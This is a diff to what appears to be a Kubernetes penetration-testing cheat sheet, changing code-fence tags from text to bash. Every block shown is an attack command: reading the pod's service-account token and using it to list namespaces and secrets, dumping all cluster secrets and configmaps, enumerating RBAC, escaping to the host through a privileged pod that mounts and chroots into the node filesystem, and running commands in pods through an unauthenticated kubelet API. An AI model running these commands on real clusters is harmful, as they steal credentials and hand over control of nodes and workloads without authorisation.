@@ -42,25 +42,25 @@ Replace `demo`, `app-pod` and other resource names with your workload. Kubernete
 <summary>Pod Enumeration from Inside</summary>
 
 {% code title="Service account JWT token — auto-mounted in pods" overflow="wrap" %}
-```text
+```bash
 cat /var/run/secrets/kubernetes.io/serviceaccount/token
 ```
 {% endcode %}
 
 {% code title="Current namespace" overflow="wrap" %}
-```text
+```bash
 cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
 ```
 {% endcode %}
 
 {% code title="K8s API server address from environment variables" overflow="wrap" %}
-```text
+```bash
 env | grep KUBERNETES
 ```
 {% endcode %}
 
 {% code title="List namespaces with SA token" overflow="wrap" %}
-```text
+```bash
 curl -sSk -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" https://kubernetes.default.svc/api/v1/namespaces
 ```
 {% endcode %}
@@ -72,19 +72,19 @@ curl -sSk -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/service
 <summary>Secrets Access</summary>
 
 {% code title="List secrets in default namespace" overflow="wrap" %}
-```text
+```bash
 curl -sSk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces/default/secrets
 ```
 {% endcode %}
 
 {% code title="All cluster secrets (if kubectl available)" overflow="wrap" %}
-```text
+```bash
 kubectl get secrets --all-namespaces -o yaml
 ```
 {% endcode %}
 
 {% code title="ConfigMaps may contain credentials" overflow="wrap" %}
-```text
+```bash
 kubectl get configmaps --all-namespaces -o yaml
 ```
 {% endcode %}
@@ -96,13 +96,13 @@ kubectl get configmaps --all-namespaces -o yaml
 <summary>RBAC Enumeration</summary>
 
 {% code title="What actions can the current service account perform?" overflow="wrap" %}
-```text
+```bash
 kubectl auth can-i --list
 ```
 {% endcode %}
 
 {% code title="Find who has cluster-admin binding" overflow="wrap" %}
-```text
+```bash
 kubectl get clusterrolebindings -o yaml | grep -A5 "subjects"
 ```
 {% endcode %}
@@ -114,7 +114,7 @@ kubectl get clusterrolebindings -o yaml | grep -A5 "subjects"
 <summary>Privileged Pod Escape</summary>
 
 {% code title="Create privileged pod with host filesystem mount — chroot into host" overflow="wrap" %}
-```text
+```bash
 kubectl run escape --image=ubuntu --restart=Never --privileged --overrides='{"spec":{"containers":[{"name":"escape","image":"ubuntu","command":["bash","-c","chroot /host bash"],"volumeMounts":[{"mountPath":"/host","name":"host"}],"securityContext":{"privileged":true}}],"volumes":[{"name":"host","hostPath":{"path":"/"}}]}}'
 ```
 {% endcode %}
@@ -126,13 +126,13 @@ kubectl run escape --image=ubuntu --restart=Never --privileged --overrides='{"sp
 <summary>Kubelet API (often unauthenticated)</summary>
 
 {% code title="List all pods on node via unauthenticated kubelet API" overflow="wrap" %}
-```text
+```bash
 curl -sk https://<NODE_IP>:10250/pods
 ```
 {% endcode %}
 
 {% code title="Execute command in any pod on the node via kubelet API" overflow="wrap" %}
-```text
+```bash
 curl -sk -X POST https://<NODE_IP>:10250/run/<ns>/<pod>/<container> -d "cmd=id"
 ```
 {% endcode %}
